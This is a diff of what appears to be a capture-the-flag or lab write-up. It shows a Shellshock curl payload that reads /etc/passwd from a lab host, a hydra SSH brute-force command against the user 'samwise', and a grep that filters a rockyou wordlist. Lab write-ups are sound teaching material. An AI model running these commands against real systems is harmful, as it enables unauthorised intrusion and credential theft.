@@ -11,5 +11,7 @@ We generated the password list with this command:
 `curl -H 'User-Agent: () { :; } echo ; echo ; /bin/cat /etc/passwd' bash -s : '' http://10.0.5.23/cgi-bing/status `
 
 When it comes to using that file to brute force, we reduced the size of the file with 
-`hydra -l samwise -P passwds.txt 10.0.5.23 -t 4 ssh`
+`cat rockyou2.txt | grep -i "samwise" > passwds.txt `
+
+
 
